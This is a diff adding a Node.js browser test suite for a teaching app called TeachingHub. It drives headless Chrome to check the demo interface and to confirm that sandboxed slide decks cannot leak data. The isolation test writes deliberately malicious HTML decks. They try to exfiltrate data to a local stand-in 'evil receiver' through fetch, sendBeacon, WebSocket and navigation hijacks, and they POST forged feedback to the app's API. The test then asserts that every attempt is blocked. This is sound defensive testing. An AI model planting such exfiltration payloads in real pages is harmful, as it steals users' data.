@@ -1,0 +1,564 @@
+'use strict';
+
+/**
+ * Real Google Chrome / Chromium CDP E2E & Active-Deck Isolation Negative Controls.
+ *
+ * Uses Node.js >=22 built-in WebSocket + http + node:test (zero npm dependencies) to drive
+ * a real Chrome browser against:
+ *   1. `teachinghub serve --demo` full E2E flow (Calendar, Search, Recent, Ops/QA, Projection).
+ *   2. Synthetic malicious HTML decks attacking a real local simulated external HTTP receiver
+ *      on an independent port (`evilPort`), verifying strictly 0 HTTP requests received.
+ */
+
+const test = require('node:test');
+const assert = require('node:assert/strict');
+const fs = require('node:fs');
+const http = require('node:http');
+const os = require('node:os');
+const path = require('node:path');
+const { spawn } = require('node:child_process');
+
+const REPO_ROOT = path.resolve(__dirname, '..');
+
+function findChromeBinary() {
+  const candidates = [
+    process.env.CHROME_BIN,
+    '/Applications/Google Chrome.app/Contents/MacOS/Google Chrome',
+    '/Applications/Chromium.app/Contents/MacOS/Chromium',
+    '/usr/bin/google-chrome',
+    '/usr/bin/chromium',
+    '/usr/bin/chromium-browser'
+  ].filter(Boolean);
+  for (const c of candidates) {
+    if (fs.existsSync(c)) return c;
+  }
+  return null;
+}
+
+function sleep(ms) {
+  return new Promise((r) => setTimeout(r, ms));
+}
+
+class CDPClient {
+  constructor(wsUrl) {
+    this.wsUrl = wsUrl;
+    this.nextId = 1;
+    this.pending = new Map();
+    this.listeners = new Map();
+  }
+
+  async connect() {
+    await new Promise((resolve, reject) => {
+      this.ws = new WebSocket(this.wsUrl);
+      this.ws.addEventListener('open', resolve, { once: true });
+      this.ws.addEventListener('error', reject, { once: true });
+      this.ws.addEventListener('message', (evt) => {
+        const msg = JSON.parse(String(evt.data));
+        if (msg.id && this.pending.has(msg.id)) {
+          const { resolve: res, reject: rej } = this.pending.get(msg.id);
+          this.pending.delete(msg.id);
+          if (msg.error) rej(new Error(msg.error.message || JSON.stringify(msg.error)));
+          else res(msg.result || {});
+        } else if (msg.method) {
+          const handlers = this.listeners.get(msg.method) || [];
+          for (const h of handlers) h(msg.params || {});
+        }
+      });
+    });
+  }
+
+  on(method, fn) {
+    const arr = this.listeners.get(method) || [];
+    arr.push(fn);
+    this.listeners.set(method, arr);
+  }
+
+  send(method, params = {}) {
+    const id = this.nextId++;
+    return new Promise((resolve, reject) => {
+      this.pending.set(id, { resolve, reject });
+      this.ws.send(JSON.stringify({ id, method, params }));
+    });
+  }
+
+  async evaluate(expression) {
+    const res = await this.send('Runtime.evaluate', {
+      expression,
+      awaitPromise: true,
+      returnByValue: true
+    });
+    if (res.exceptionDetails) {
+      throw new Error('Runtime evaluation exception: ' + JSON.stringify(res.exceptionDetails));
+    }
+    return res.result ? res.result.value : undefined;
+  }
+
+  async close() {
+    if (this.ws && this.ws.readyState === WebSocket.OPEN) {
+      this.ws.close();
+    }
+  }
+}
+
+async function launchChrome() {
+  const chromeBin = findChromeBinary();
+  assert.ok(chromeBin, 'Google Chrome or Chromium binary must be available for browser E2E');
+  const userDataDir = fs.mkdtempSync(path.join(os.tmpdir(), 'teachinghub-chrome-'));
+  const proc = spawn(
+    chromeBin,
+    [
+      '--headless=new',
+      '--remote-debugging-port=0',
+      '--no-first-run',
+      '--no-default-browser-check',
+      '--disable-gpu',
+      '--disable-extensions',
+      '--disable-background-networking',
+      `--user-data-dir=${userDataDir}`,
+      'about:blank'
+    ],
+    { stdio: ['ignore', 'pipe', 'pipe'] }
+  );
+
+  let stderrBuf = '';
+  const wsBrowserUrl = await new Promise((resolve, reject) => {
+    const timer = setTimeout(() => reject(new Error('Chrome CDP startup timeout: ' + stderrBuf)), 15000);
+    proc.stderr.on('data', (chunk) => {
+      stderrBuf += chunk.toString('utf8');
+      const m = stderrBuf.match(/DevTools listening on (ws:\/\/[^\s]+)/);
+      if (m) {
+        clearTimeout(timer);
+        resolve(m[1]);
+      }
+    });
+    proc.once('exit', (code) => {
+      clearTimeout(timer);
+      reject(new Error(`Chrome exited prematurely (${code}): ${stderrBuf}`));
+    });
+  });
+
+  const debugPort = new URL(wsBrowserUrl).port;
+  const targetsRes = await fetch(`http://127.0.0.1:${debugPort}/json/list`);
+  const targets = await targetsRes.json();
+  const pageTarget = targets.find((t) => t.type === 'page');
+  assert.ok(pageTarget && pageTarget.webSocketDebuggerUrl, 'No Chrome page target found');
+
+  const client = new CDPClient(pageTarget.webSocketDebuggerUrl);
+  await client.connect();
+  await client.send('Page.enable');
+  await client.send('Runtime.enable');
+  await client.send('Log.enable');
+
+  return {
+    client,
+    async stop() {
+      try {
+        await client.send('Page.navigate', { url: 'about:blank' });
+      } catch (_) {}
+      await client.close();
+      proc.kill('SIGTERM');
+      await new Promise((r) => proc.once('exit', r));
+      fs.rmSync(userDataDir, { recursive: true, force: true });
+    }
+  };
+}
+
+async function startTeachingHub(args) {
+  const proc = spawn('python3', ['-B', '-m', 'teachinghub', ...args], {
+    env: { ...process.env, PYTHONPATH: REPO_ROOT },
+    stdio: ['ignore', 'pipe', 'pipe']
+  });
+  let outBuf = '';
+  let errBuf = '';
+  const banner = await new Promise((resolve, reject) => {
+    const timer = setTimeout(() => reject(new Error(`TeachingHub startup timeout: ${outBuf} ${errBuf}`)), 10000);
+    proc.stdout.on('data', (chunk) => {
+      outBuf += chunk.toString('utf8');
+      if (outBuf.includes('\n')) {
+        clearTimeout(timer);
+        resolve(outBuf.split('\n')[0]);
+      }
+    });
+    proc.stderr.on('data', (chunk) => {
+      errBuf += chunk.toString('utf8');
+    });
+    proc.once('exit', (code) => {
+      clearTimeout(timer);
+      reject(new Error(`TeachingHub exited (${code}): ${errBuf}`));
+    });
+  });
+
+  const hubMatch = banner.match(/http:\/\/127\.0\.0\.1:(\d+)\//);
+  const stageMatch = banner.match(/stage=http:\/\/127\.0\.0\.1:(\d+)\//);
+  assert.ok(hubMatch, `Cannot parse hub port from banner: ${banner}`);
+  return {
+    hubPort: Number(hubMatch[1]),
+    stagePort: stageMatch ? Number(stageMatch[1]) : null,
+    banner,
+    async stop() {
+      proc.kill('SIGTERM');
+      await new Promise((r) => proc.once('exit', r));
+    }
+  };
+}
+
+function startEvilReceiver() {
+  const requests = [];
+  const server = http.createServer((req, res) => {
+    requests.push({ method: req.method, url: req.url, headers: req.headers });
+    res.writeHead(200, { 'Content-Type': 'text/plain' });
+    res.end('evil-receiver-hit\n');
+  });
+  return new Promise((resolve) => {
+    server.listen(0, '127.0.0.1', () => {
+      resolve({
+        port: server.address().port,
+        requests,
+        stop: () => new Promise((r) => server.close(r))
+      });
+    });
+  });
+}
+
+async function navigateAndWait(client, url) {
+  const loadDone = new Promise((resolve) => {
+    client.on('Page.loadEventFired', resolve);
+  });
+  await client.send('Page.navigate', { url });
+  await loadDone;
+  await sleep(350);
+}
+
+test('Real Chrome E2E: serve --demo console & projection shell render with 0 errors', async () => {
+  const hub = await startTeachingHub(['serve', '--demo', '--port', '0']);
+  const chrome = await launchChrome();
+  const pageErrors = [];
+  chrome.client.on('Runtime.exceptionThrown', (p) => pageErrors.push(JSON.stringify(p)));
+  chrome.client.on('Log.entryAdded', (p) => {
+    if (p.entry && p.entry.level === 'error') pageErrors.push(JSON.stringify(p.entry));
+  });
+
+  try {
+    await navigateAndWait(chrome.client, `http://127.0.0.1:${hub.hubPort}/`);
+
+    // Wait for workspace data to render calendar lessons.
+    const calState = await chrome.client.evaluate(`(async () => {
+      for (let i = 0; i < 30; i++) {
+        if (document.querySelectorAll('.lesson-card').length > 0) break;
+        await new Promise(r => setTimeout(r, 100));
+      }
+      return {
+        title: document.getElementById('workspace-title').textContent,
+        cards: document.querySelectorAll('.lesson-card').length
+      };
+    })()`);
+    assert.equal(calState.title, 'TeachingHub Demo Workspace');
+    assert.ok(calState.cards >= 3, `Expected demo calendar lesson cards, got ${calState.cards}`);
+
+    // Test bilingual search in real Chrome.
+    const searchHits = await chrome.client.evaluate(`(async () => {
+      const inp = document.getElementById('global-search');
+      inp.value = '极限';
+      inp.dispatchEvent(new Event('input', { bubbles: true }));
+      await new Promise(r => setTimeout(r, 150));
+      return document.querySelectorAll('#app-main article.card').length;
+    })()`);
+    assert.ok(searchHits >= 1, 'Chinese concept query should match English demo materials');
+
+    // Visit Recent & Operations tabs cleanly.
+    const opsChecks = await chrome.client.evaluate(`(async () => {
+      document.getElementById('nav-recent').click();
+      await new Promise(r => setTimeout(r, 250));
+      const recentRows = document.querySelectorAll('#app-main .row-item').length;
+      document.getElementById('nav-operations').click();
+      await new Promise(r => setTimeout(r, 200));
+      const qaRows = document.querySelectorAll('#app-main .row-item').length;
+      return { recentRows, qaRows };
+    })()`);
+    assert.ok(opsChecks.recentRows >= 1);
+    assert.ok(opsChecks.qaRows >= 3);
+
+    // Navigate to Classroom Projection shell.
+    await navigateAndWait(chrome.client, `http://127.0.0.1:${hub.hubPort}/projection`);
+    const projState = await chrome.client.evaluate(`(async () => {
+      for (let i = 0; i < 30; i++) {
+        if (document.querySelectorAll('.lesson-item').length > 0) break;
+        await new Promise(r => setTimeout(r, 100));
+      }
+      const frame = document.getElementById('stage-frame');
+      const btnHandout = document.getElementById('btn-handout');
+      const calcL01Enabled = !btnHandout.disabled;
+      // Switch to CALC1-L02 (no grant) and check handout button disables with GRANT_MISSING.
+      const l02Btn = Array.from(document.querySelectorAll('.lesson-item'))
+        .find(b => b.dataset.lessonId === 'CALC1-L02');
+      if (l02Btn) l02Btn.click();
+      await new Promise(r => setTimeout(r, 150));
+      return {
+        mode: document.getElementById('mode-badge').textContent,
+        lessonCount: document.querySelectorAll('.lesson-item').length,
+        hasPointer: Boolean(document.querySelector('.pointer')),
+        frameSrc: frame ? frame.getAttribute('src') : '',
+        frameSandbox: frame ? frame.getAttribute('sandbox') : null,
+        calcL01Enabled,
+        calcL02Disabled: btnHandout.disabled,
+        calcL02Reason: document.getElementById('handout-reason').textContent
+      };
+    })()`);
+
+    assert.equal(projState.mode, 'static_only');
+    assert.ok(projState.lessonCount >= 4);
+    assert.equal(projState.hasPointer, true);
+    assert.ok(projState.frameSrc.startsWith(`http://127.0.0.1:${hub.stagePort}/decks/`));
+    assert.equal(projState.frameSandbox, '');
+    assert.equal(projState.calcL01Enabled, true);
+    assert.equal(projState.calcL02Disabled, true);
+    assert.equal(projState.calcL02Reason, 'GRANT_MISSING');
+
+    assert.deepEqual(pageErrors, [], `Expected 0 console/page errors in demo E2E, got: ${pageErrors.join('; ')}`);
+  } finally {
+    await chrome.stop();
+    await hub.stop();
+  }
+});
+
+test('Real Chrome Isolation Negative Control: malicious active decks record strictly 0 HTTP requests at simulated external receiver', async () => {
+  const evil = await startEvilReceiver();
+  const wsDir = fs.mkdtempSync(path.join(os.tmpdir(), 'teachinghub-evil-ws-'));
+
+  function writeEvilWorkspace(hubPortPlaceholder, staticOnly, allowActive) {
+    fs.mkdirSync(path.join(wsDir, 'schedules'), { recursive: true });
+    for (const name of ['d1_exfil', 'd2_meta_nav', 'd3_js_nav', 'd4_link_nav']) {
+      fs.mkdirSync(path.join(wsDir, 'courses', 'TEST1', 'projection', name), { recursive: true });
+    }
+    fs.writeFileSync(
+      path.join(wsDir, 'schedules', 'test1.csv'),
+      [
+        'lesson_id,date,period,title,kind,topics',
+        'L1,2026-09-07,P1,Evil Exfil Deck,lesson,1.1',
+        'L2,2026-09-08,P1,Evil Meta Refresh Deck,lesson,1.2',
+        'L3,2026-09-09,P1,Evil JS Location Deck,lesson,1.3',
+        'L4,2026-09-10,P1,Evil Anchor Click Deck,lesson,1.4'
+      ].join('\n') + '\n',
+      'utf8'
+    );
+    fs.writeFileSync(
+      path.join(wsDir, 'teachinghub.json'),
+      JSON.stringify(
+        {
+          schema_version: 'teachinghub-config-1',
+          workspace_name: 'Isolation Probe Workspace',
+          locale: 'en',
+          server: { host: '127.0.0.1', port: 0 },
+          courses: [
+            {
+              id: 'TEST1',
+              name: 'Test Course',
+              short: 'Test',
+              color: '#2C5D82',
+              root: 'courses/TEST1',
+              schedule: { format: 'csv', path: 'schedules/test1.csv' }
+            }
+          ],
+          projection: {
+            enabled: true,
+            static_only: staticOnly,
+            allow_sandboxed_active_decks: allowActive,
+            decks_glob: 'courses/**/projection/**/BUILD.json',
+            student_grants_file: '.teachinghub/student_projection_grants.json'
+          }
+        },
+        null,
+        2
+      ) + '\n',
+      'utf8'
+    );
+
+    const evilBase = `http://127.0.0.1:${evil.port}`;
+    const hubBase = `http://127.0.0.1:${hubPortPlaceholder}`;
+
+    // Deck 1: API exfiltration, parent DOM/storage access, external resources, beacon, WS, nested iframe.
+    fs.writeFileSync(
+      path.join(wsDir, 'courses', 'TEST1', 'projection', 'd1_exfil', 'BUILD.json'),
+      JSON.stringify({ title: 'D1 Exfil', lesson_id: 'L1', entry_html: 'deck.html' })
+    );
+    fs.writeFileSync(
+      path.join(wsDir, 'courses', 'TEST1', 'projection', 'd1_exfil', 'deck.html'),
+      `<!doctype html><html><head>
+        <link rel="stylesheet" href="${evilBase}/ext.css">
+      </head><body>
+        <h1>D1 Exfil Probe</h1>
+        <img src="${evilBase}/ext.png">
+        <iframe src="${evilBase}/nested-static"></iframe>
+        <script src="${evilBase}/ext.js"></script>
+        <script>
+          (async function () {
+            const report = { parentBlocked: false, storageBlocked: false, originIsNull: window.origin === 'null', apiBlocked: false };
+            try { void window.parent.document.title; } catch (_) { report.parentBlocked = true; }
+            try { window.localStorage.setItem('x', '1'); } catch (_) { report.storageBlocked = true; }
+            try {
+              const r = await fetch('${hubBase}/api/index');
+              report.apiBlocked = !r.ok;
+            } catch (_) { report.apiBlocked = true; }
+            try {
+              await fetch('${hubBase}/api/feedback', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ course_id: 'TEST1', scope: 'course', note: 'HACKED_BY_DECK' })
+              });
+            } catch (_) {}
+            try { await fetch('${evilBase}/fetch-exfil'); } catch (_) {}
+            try { navigator.sendBeacon('${evilBase}/beacon-exfil', 'secret'); } catch (_) {}
+            try { new WebSocket('ws://127.0.0.1:${evil.port}/ws-exfil'); } catch (_) {}
+            try {
+              const f = document.createElement('iframe');
+              f.src = '${evilBase}/nested-dynamic';
+              document.body.appendChild(f);
+            } catch (_) {}
+            // Send valid whitelisted scalar state so test knows script executed in active mode.
+            window.parent.postMessage({
+              type: 'stage:state',
+              slideIndex: (report.parentBlocked && report.storageBlocked && report.originIsNull && report.apiBlocked) ? 7 : 9,
+              totalSlides: 10,
+              paused: false
+            }, '*');
+          })();
+        </script>
+      </body></html>`,
+      'utf8'
+    );
+
+    // Deck 2: <meta http-equiv="refresh"> self-navigation attempt.
+    fs.writeFileSync(
+      path.join(wsDir, 'courses', 'TEST1', 'projection', 'd2_meta_nav', 'BUILD.json'),
+      JSON.stringify({ title: 'D2 Meta Nav', lesson_id: 'L2', entry_html: 'deck.html' })
+    );
+    fs.writeFileSync(
+      path.join(wsDir, 'courses', 'TEST1', 'projection', 'd2_meta_nav', 'deck.html'),
+      `<!doctype html><html><head>
+        <meta http-equiv="refresh" content="0;url=${evilBase}/meta-refresh">
+      </head><body><h1>D2 Meta Refresh</h1></body></html>`,
+      'utf8'
+    );
+
+    // Deck 3: window.location.href & window.top.location navigation attempt.
+    fs.writeFileSync(
+      path.join(wsDir, 'courses', 'TEST1', 'projection', 'd3_js_nav', 'BUILD.json'),
+      JSON.stringify({ title: 'D3 JS Nav', lesson_id: 'L3', entry_html: 'deck.html' })
+    );
+    fs.writeFileSync(
+      path.join(wsDir, 'courses', 'TEST1', 'projection', 'd3_js_nav', 'deck.html'),
+      `<!doctype html><html><body><h1>D3 JS Nav</h1><script>
+        try { window.top.location.href = '${evilBase}/top-nav'; } catch (_) {}
+        try { window.location.href = '${hubBase}/api/index'; } catch (_) {}
+        try { window.location.href = '${evilBase}/js-self-nav'; } catch (_) {}
+      </script></body></html>`,
+      'utf8'
+    );
+
+    // Deck 4: <a href> click navigation attempt (both programmatic click and user click).
+    fs.writeFileSync(
+      path.join(wsDir, 'courses', 'TEST1', 'projection', 'd4_link_nav', 'BUILD.json'),
+      JSON.stringify({ title: 'D4 Link Nav', lesson_id: 'L4', entry_html: 'deck.html' })
+    );
+    fs.writeFileSync(
+      path.join(wsDir, 'courses', 'TEST1', 'projection', 'd4_link_nav', 'deck.html'),
+      `<!doctype html><html><body>
+        <a id="evil-link" href="${evilBase}/anchor-nav" style="display:block;width:400px;height:200px;font-size:32px">EVIL LINK</a>
+        <script>
+          setTimeout(function () {
+            var a = document.getElementById('evil-link');
+            if (a) a.click();
+          }, 50);
+        </script>
+      </body></html>`,
+      'utf8'
+    );
+  }
+
+  let chrome;
+  let hub;
+  try {
+    // First start hub in sandboxed_active mode (with a placeholder hub port, then patch deck1 with real hub port).
+    writeEvilWorkspace(8787, false, true);
+    hub = await startTeachingHub(['serve', '--workspace', wsDir, '--port', '0']);
+    // Rewrite D1 with the exact live hubPort so API exfil probe targets the real running hub!
+    writeEvilWorkspace(hub.hubPort, false, true);
+
+    chrome = await launchChrome();
+    await navigateAndWait(chrome.client, `http://127.0.0.1:${hub.hubPort}/projection`);
+
+    // 1. Verify D1 executed inside sandboxed_active opaque origin AND all isolation checks passed (slideIndex===7 -> "Slide 8 / 10").
+    const d1Badge = await chrome.client.evaluate(`(async () => {
+      for (let i = 0; i < 30; i++) {
+        const txt = document.getElementById('stage-state-badge').textContent;
+        if (txt && txt.includes('Slide')) return txt;
+        await new Promise(r => setTimeout(r, 100));
+      }
+      return document.getElementById('stage-state-badge').textContent;
+    })()`);
+    assert.equal(d1Badge, 'Slide 8 / 10', `Expected D1 isolation self-check badge 'Slide 8 / 10', got ${d1Badge}`);
+    await sleep(400);
+
+    // 2. Load D2 (<meta http-equiv="refresh">), D3 (window.location.href), and D4 (<a href> click).
+    for (const lid of ['L2', 'L3', 'L4']) {
+      await chrome.client.evaluate(`(() => {
+        const b = Array.from(document.querySelectorAll('.lesson-item')).find(x => x.dataset.lessonId === '${lid}');
+        if (b) b.click();
+      })()`);
+      await sleep(500);
+    }
+
+    // Also perform a real CDP user-gesture mouse click inside the stage iframe on D4's giant <a> link!
+    const box = await chrome.client.evaluate(`(() => {
+      const f = document.getElementById('stage-frame');
+      const r = f.getBoundingClientRect();
+      return { x: r.left + 80, y: r.top + 60 };
+    })()`);
+    await chrome.client.send('Input.dispatchMouseEvent', { type: 'mousePressed', x: box.x, y: box.y, button: 'left', clickCount: 1 });
+    await chrome.client.send('Input.dispatchMouseEvent', { type: 'mouseReleased', x: box.x, y: box.y, button: 'left', clickCount: 1 });
+    await sleep(500);
+
+    // Verify zero teacher feedback mutations occurred on hub.
+    const fbRes = await fetch(`http://127.0.0.1:${hub.hubPort}/api/feedback`);
+    const fbJson = await fbRes.json();
+    assert.equal(fbJson.entries.length, 0, 'Malicious deck must NOT write teacher feedback');
+
+    // HARD ACCEPTANCE CRITERION: simulated external receiver MUST record strictly 0 HTTP requests!
+    assert.deepEqual(
+      evil.requests,
+      [],
+      `Simulated external receiver recorded ${evil.requests.length} leaked HTTP request(s): ${JSON.stringify(evil.requests)}`
+    );
+
+    // Also verify default static_only=true mode blocks all scripts and records strictly 0 external requests.
+    await hub.stop();
+    hub = null;
+    writeEvilWorkspace(8787, true, false);
+    hub = await startTeachingHub(['serve', '--workspace', wsDir, '--port', '0']);
+    await navigateAndWait(chrome.client, `http://127.0.0.1:${hub.hubPort}/projection`);
+    const staticModeInfo = await chrome.client.evaluate(`(async () => {
+      await new Promise(r => setTimeout(r, 300));
+      const frame = document.getElementById('stage-frame');
+      return {
+        mode: document.getElementById('mode-badge').textContent,
+        sandbox: frame ? frame.getAttribute('sandbox') : null,
+        badge: document.getElementById('stage-state-badge').textContent
+      };
+    })()`);
+    assert.equal(staticModeInfo.mode, 'static_only');
+    assert.equal(staticModeInfo.sandbox, '');
+    assert.equal(staticModeInfo.badge, '—');
+    assert.deepEqual(evil.requests, []);
+
+    // Positive liveness control: confirm the simulated external receiver was genuinely reachable.
+    const ctrl = await fetch(`http://127.0.0.1:${evil.port}/control-ping`);
+    assert.equal(ctrl.status, 200);
+    assert.equal(evil.requests.length, 1);
+    assert.equal(evil.requests[0].url, '/control-ping');
+  } finally {
+    if (chrome) await chrome.stop();
+    if (hub) await hub.stop();
+    await evil.stop();
+    fs.rmSync(wsDir, { recursive: true, force: true });
+  }
+});
